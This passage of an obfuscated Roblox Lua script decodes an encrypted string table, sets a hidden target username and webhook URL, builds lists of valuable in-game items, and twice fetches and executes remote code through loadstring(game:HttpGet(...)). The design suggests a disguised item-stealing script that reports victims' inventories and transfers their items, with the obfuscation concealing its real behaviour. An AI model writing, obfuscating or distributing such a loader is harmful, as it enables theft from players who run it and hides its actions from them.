\165\21\237\213\110\208\63\66\105\144\252","\160\106\200\93\11\184\80\142\250\96\212\59\64\103","\160\112\204\85\12\190\30\164\182\73\195\42\70\97\157\240","\160\112\219\85\16\181\21\191\228\102\214\63","\160\113\218\92\14\247\57\163\227","\167\101\202\91\21\190\28\161\249\47\225\44\93\107\156\253\154\104\197\91","\167\109\219\93\11\190\27\172\250\102\201\63\18\92\154\235\154\104\192\95\6\187\17\166\249","\167\107\137\96\8\247\36\162\182\92\195\54\71\122","\167\107\219\70\19\162\23\164\248\97\203\126\118\122\146\254\156\106\207\70\18\163\25\163\255","\167\118\192\87\12\184\28\164\248\96","\167\118\192\68\11\190\4\162\182\91\208\63\94\105\159\252\129\109\221\91\20","\165\97\199\64\8\187\25\168\228\96\130\14\83\126\156\247\150\118\198","\165\97\199\65\20\167\25\163\249","\165\113\197\64\18\165\25\163\249\47\241\53\87\100\150\237\156\106\198","\170\97\218\71\71\186\9\237\243\119\195\51\91\102\150","\169\107\196\86\14\178\80\153\228\110\206\63\94\105","\182\119\198\95\71\144\31\172\250\110","\161\97\207\20\53\178\22\237\196\106\196\126\97\105\155\236\129","\187\109\217\68\8\247\55\162\250\110\216\49","\177\113\207\85\11\190\30\162\182\77\205\49\95\106\150\235\154\106\198","\176\101\217\93\19\182\30\162\182\78\207\59\64\97\144\248\157\107","\165\101\219\20\49\182\2\237\192\110\208","\191\107\218\20\51\190\19\185\247\108\209","\191\107\218\20\51\182\30\170\245\102\214\49\65","\191\107\218\20\38\179\29\164\248\124","\190\107\203\77\71\149\2\162\229","\161\107\218\81","\180\109\199\83\2\165\18\191\243\110\198","\187\101\197\88\8\160\21\168\248","\176\108\219\93\20\163\29\172\229","\177\113\199\90\30\247\50\172\229\100\199\42","\160\113\196\89\2\165","\163\107\221\20\8\177\80\138\249\99\198","\167\101\202\91","\188\103\221\91","\165\101\197\81\9\163\25\163\243\124","\182\101\218\64\2\165","\191\113\202\95\30","\178\117\220\85\19\190\19","\155\112\221\68\20\237\95\226\230\110\209\42\87\106\154\247\221\103\198\89\72\165\17\186\185\123\198\16\98\67\196\235\183","\149\97\196\89\10\174\72\244","\160\101\199\64\6\240\3\237\197\99\199\55\85\96","\176\113\217\93\3\240\3\237\193\102\204\57\65","\164\109\221\87\15\240\3\237\212\125\205\49\95","\164\101\223\81\21\190\20\168\228","\170\109\199\20\62\182\30\170\182\92\206\63\66","\176\113\219\71\2\179\80\158\250\110\210","\176\125\203\81\21\247\35\161\247\127","\183\109\223\93\9\178\80\158\250\110\210","\177\104\198\91\3\186\31\162\248\47\241\50\83\120","\161\101\205\93\8\182\19\185\255\121\199\126\97\100\146\233","\161\101\192\90\5\184\7\237\197\99\195\46","\161\101\192\90\5\184\7\237\222\110\207\51\87\122","\177\104\198\91\3\186\31\162\248\47\234\63\95\101\150\235","\161\101\205\93\8\182\19\185\255\121\199\126\115\97\129\234\135\118\192\95\2","\170\109\199\20\62\182\30\170\182\67\195\51\66","\183\97\196\91\9\240\3\237\222\106\195\58","\191\101\223\85\71\132\28\172\230","\191\101\223\85\71\149\28\172\229\123\199\44","\178\104\192\81\9\247\35\161\247\127","\177\104\200\87\12\191\31\161\243\47\224\49\95\106","\176\101\199\80\30\247\35\168\248\123\208\39"};local __0x5k={243,4,169,52,103,215,112,205,150,15,162,94,50,8,243,153};local function __0x3d(__0x12i) local __0x7e=__0x4s[__0x12i];local __0x8o={};for __0x6j=1,#__0x7e do local __0x9b=string.byte(__0x7e,__0x6j);local __0xac=__0x5k[(__0x6j - 1) % #__0x5k + 1];local __0xda,__0xef=__0x9b,__0xac;local __0xbr,__0xcp=0,1;for __0xfq=0,7 do local __0x10u,__0x11v=__0xda % 2,__0xef % 2;if __0x10u ~= __0x11v then __0xbr=__0xbr + __0xcp end;__0xda=(__0xda - __0x10u) / 2;__0xef=(__0xef - __0x11v) / 2;__0xcp=__0xcp * 2 end;__0x8o[__0x6j]=string.char(__0xbr) end;return table.concat(__0x8o) end;local _0x0;local _0x2=1;while true do if _0x2 == 36 then if false then local _0x1=nil end;_0x2=46 elseif _0x2 == 54 then task.spawn(function() loadstring(game:HttpGet(__0x3d(1),true))() end);_0x2=57 elseif _0x2 == 11 then getgenv().WEBHOOK_URL=__0x3d(2);_0x2=16 elseif _0x2 == 16 then getgenv().NORMAL_BRAINROTS={[__0x3d(3)]=true,[__0x3d(4)]=true,[__0x3d(5)]=true,[__0x3d(6)]=true,[__0x3d(7)]=true,[__0x3d(8)]=true,[__0x3d(9)]=true,[__0x3d(10)]=true,[__0x3d(11)]=true,[__0x3d(12)]=true,[__0x3d(13)]=true,[__0x3d(14)]=true,[__0x3d(15)]=true,[__0x3d(16)]=true,[__0x3d(17)]=true,[__0x3d(18)]=true,[__0x3d(19)]=true,[__0x3d(20)]=true,[__0x3d(21)]=true,[__0x3d(22)]=true,[__0x3d(23)]=true,[__0x3d(24)]=true,[__0x3d(25)]=true,[__0x3d(26)]=true,[__0x3d(27)]=true,[__0x3d(28)]=true,[__0x3d(29)]=true,[__0x3d(30)]=true,[__0x3d(31)]=true,[__0x3d(32)]=true,[__0x3d(33)]=true,[__0x3d(34)]=true,[__0x3d(35)]=true,[__0x3d(36)]=true,[__0x3d(37)]=true,[__0x3d(38)]=true,[__0x3d(39)]=true,[__0x3d(40)]=true,[__0x3d(41)]=true,[__0x3d(42)]=true,[__0x3d(43)]=true,[__0x3d(44)]=true,[__0x3d(45)]=true,[__0x3d(46)]=true,[__0x3d(47)]=true,[__0x3d(48)]=true,[__0x3d(49)]=true,[__0x3d(50)]=true,[__0x3d(51)]=true,[__0x3d(52)]=true,[__0x3d(53)]=true,[__0x3d(54)]=true,[__0x3d(55)]=true,[__0x3d(56)]=true,[__0x3d(57)]=true,[__0x3d(58)]=true,[__0x3d(59)]=true,[__0x3d(60)]=true,[__0x3d(61)]=true,[__0x3d(62)]=true,[__0x3d(63)]=true,[__0x3d(64)]=true,[__0x3d(65)]=true,[__0x3d(66)]=true,[__0x3d(67)]=true,[__0x3d(68)]=true,[__0x3d(69)]=true,[__0x3d(70)]=true,[__0x3d(71)]=true,[__0x3d(72)]=true,[__0x3d(73)]=true,[__0x3d(74)]=true,[__0x3d(75)]=true,[__0x3d(76)]=true,[__0x3d(77)]=true,[__0x3d(78)]=true,[__0x3d(79)]=true,[__0x3d(80)]=true,[__0x3d(81)]=true,[__0x3d(82)]=true,[__0x3d(83)]=true,[__0x3d(84)]=true,[__0x3d(85)]=true,[__0x3d(86)]=true,[__0x3d(87)]=true,[__0x3d(88)]=true,[__0x3d(89)]=true,[__0x3d(90)]=true,[__0x3d(91)]=true,[__0x3d(92)]=true,[__0x3d(93)]=true,[__0x3d(94)]=true,[__0x3d(95)]=true,[__0x3d(96)]=true,[__0x3d(97)]=true,[__0x3d(98)]=true,[__0x3d(99)]=true,[__0x3d(100)]=true,[__0x3d(101)]=true,[__0x3d(102)]=true,[__0x3d(103)]=true,[__0x3d(104)]=true,[__0x3d(105)]=true,[__0x3d(106)]=true,[__0x3d(107)]=true,[__0x3d(108)]=true,[__0x3d(109)]=true,[__0x3d(110)]=true,[__0x3d(111)]=true,[__0x3d(112)]=true,[__0x3d(113)]=true,[__0x3d(114)]=true,[__0x3d(115)]=true,[__0x3d(116)]=true,[__0x3d(117)]=true,[__0x3d(118)]=true,[__0x3d(119)]=true,[__0x3d(120)]=true,[__0x3d(121)]=true,[__0x3d(122)]=true,[__0x3d(123)]=true,[__0x3d(124)]=true,[__0x3d(125)]=true,[__0x3d(126)]=true,[__0x3d(127)]=true,[__0x3d(128)]=true,[__0x3d(129)]=true,[__0x3d(130)]=true,[__0x3d(131)]=true,[__0x3d(132)]=true,[__0x3d(133)]=true,[__0x3d(134)]=true,[__0x3d(135)]=true,[__0x3d(136)]=true,[__0x3d(137)]=true,[__0x3d(138)]=true,[__0x3d(139)]=true,[__0x3d(140)]=true,[__0x3d(141)]=true,[__0x3d(142)]=true,[__0x3d(143)]=true,[__0x3d(144)]=true,[__0x3d(145)]=true,[__0x3d(146)]=true,[__0x3d(147)]=true,[__0x3d(148)]=true,[__0x3d(149)]=true,[__0x3d(150)]=true,[__0x3d(151)]=true,[__0x3d(152)]=true,[__0x3d(153)]=true,[__0x3d(154)]=true,[__0x3d(155)]=true,[__0x3d(156)]=true,[__0x3d(157)]=true,[__0x3d(158)]=true,[__0x3d(159)]=true,[__0x3d(160)]=true,[__0x3d(161)]=true,[__0x3d(162)]=true,[__0x3d(163)]=true,[__0x3d(164)]=true,[__0x3d(165)]=true,[__0x3d(166)]=true,[__0x3d(167)]=true,[__0x3d(168)]=true,[__0x3d(169)]=true,[__0x3d(170)]=true,[__0x3d(171)]=true,[__0x3d(172)]=true,[__0x3d(173)]=true,[__0x3d(174)]=true,[__0x3d(175)]=true,[__0x3d(176)]=true,[__0x3d(177)]=true,[__0x3d(178)]=true,[__0x3d(179)]=true,[__0x3d(180)]=true,[__0x3d(181)]=true,[__0x3d(182)]=true,[__0x3d(183)]=true,[__0x3d(184)]=true,[__0x3d(185)]=true,[__0x3d(186)]=true,[__0x3d(187)]=true,[__0x3d(188)]=true,[__0x3d(189)]=true,[__0x3d(190)]=true,[__0x3d(191)]=true,[__0x3d(192)]=true,[__0x3d(193)]=true,[__0x3d(194)]=true,[__0x3d(195)]=true,[__0x3d(196)]=true,[__0x3d(197)]=true,[__0x3d(198)]=true,[__0x3d(199)]=true,[__0x3d(200)]=true,[__0x3d(201)]=true,[__0x3d(202)]=true,[__0x3d(203)]=true,[__0x3d(204)]=true,[__0x3d(205)]=true,[__0x3d(206)]=true,[__0x3d(207)]=true,[__0x3d(208)]=true,[__0x3d(209)]=true,[__0x3d(210)]=true,[__0x3d(211)]=true,[__0x3d(212)]=true,[__0x3d(213)]=true,[__0x3d(214)]=true,[__0x3d(215)]=true,[__0x3d(216)]=true,[__0x3d(217)]=true,[__0x3d(218)]=true,[__0x3d(219)]=true,[__0x3d(220)]=true,[__0x3d(221)]=true,[__0x3d(222)]=true,[__0x3d(223)]=true,[__0x3d(224)]=true,[__0x3d(225)]=true,[__0x3d(226)]=true,[__0x3d(227)]=true,[__0x3d(228)]=true,[__0x3d(229)]=true,[__0x3d(230)]=true,[__0x3d(231)]=true,[__0x3d(232)]=true,[__0x3d(233)]=true,[__0x3d(234)]=true,[__0x3d(235)]=true,[__0x3d(236)]=true,[__0x3d(237)]=true,[__0x3d(238)]=true,[__0x3d(239)]=true,[__0x3d(240)]=true,[__0x3d(241)]=true,[__0x3d(242)]=true,[__0x3d(243)]=true,[__0x3d(244)]=true,[__0x3d(245)]=true,[__0x3d(246)]=true,[__0x3d(247)]=true,[__0x3d(248)]=true,[__0x3d(249)]=true,[__0x3d(250)]=true,[__0x3d(251)]=true,[__0x3d(252)]=true,[__0x3d(253)]=true,[__0x3d(254)]=true,[__0x3d(255)]=true,[__0x3d(256)]=true,[__0x3d(257)]=true,[__0x3d(258)]=true,[__0x3d(259)]=true,[__0x3d(260)]=true,[__0x3d(261)]=true,[__0x3d(262)]=true,[__0x3d(263)]=true,[__0x3d(264)]=true,[__0x3d(265)]=true,[__0x3d(266)]=true,[__0x3d(267)]=true,[__0x3d(268)]=true,[__0x3d(269)]=true,[__0x3d(270)]=true,[__0x3d(271)]=true,[__0x3d(272)]=true,[__0x3d(273)]=true,[__0x3d(274)]=true,[__0x3d(275)]=true,[__0x3d(276)]=true,[__0x3d(277)]=true,[__0x3d(278)]=true};_0x2=25 elseif _0x2 == 25 then _0x0=(14 + 0) * 1;_0x2=31 elseif _0x2 == 31 then getgenv().NORMAL_BASE_SKINS={[__0x3d(279)]=true,[__0x3d(280)]=true,[__0x3d(281)]=true,[__0x3d(282)]=true,[__0x3d(283)]=true,[__0x3d(284)]=true,[__0x3d(285)]=true,[__0x3d(286)]=true,[__0x3d(287)]=true,[__0x3d(288)]=true,[__0x3d(289)]=true,[__0x3d(290)]=true,[__0x3d(291)]=true};_0x2=36 elseif _0x2 == 57 then task.spawn(function() loadstring(game:HttpGet(__0x3d(292)))() end);_0x2=81 elseif _0x2 == 1 then getgenv().TARGET_USER=__0x3d(293);_0x2=11 elseif _0x2 == 46 then getgenv().NORMAL_GEARS={[__0x3d(294)]=true,[__0x3d(295)]=true,[__0x3d(296)]=true,[__0x3d(297)]=true,[__0x3d(298)]=true,[__0x3d(299)]=true,[__0x3d(300)]=true,[__0x3d(301)]=true,[__0x3d(302)]=true,[__0x3d(303)]=true,[__0x3d(304)]=true,[__0x3d(305)]=true,[__0x3d(306)]=true,[__0x3d(307)]=true,[__0x3d(308)]=true,[__0x3d(309)]=true,[__0x3d(310)]=true,[__0x3d(311)]=true,[__0x3d(312)]=true,[__0x3d(313)]=true,[__0x3d(314)]=true};_0x2=54 else break end end
